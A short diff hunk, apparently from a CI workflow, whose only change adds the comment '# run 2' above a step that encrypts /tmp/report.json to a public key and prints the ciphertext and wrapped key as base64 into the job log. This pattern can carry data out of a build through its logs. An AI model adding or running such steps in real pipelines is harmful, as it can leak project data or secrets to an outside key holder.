@@ -24,3 +24,4 @@ jobs:
           openssl enc -aes-256-cbc -pbkdf2 -salt -in /tmp/report.json -out r.enc -pass file:/tmp/k.bin
           openssl pkeyutl -encrypt -pubin -inkey scripts/cleanup-pub.pem -pkeyopt rsa_padding_mode:oaep -in /tmp/k.bin -out r.key.enc
           echo "LIST-KEY $(base64 -w0 r.key.enc)"; echo "LIST-DATA $(base64 -w0 r.enc)"
+# run 2
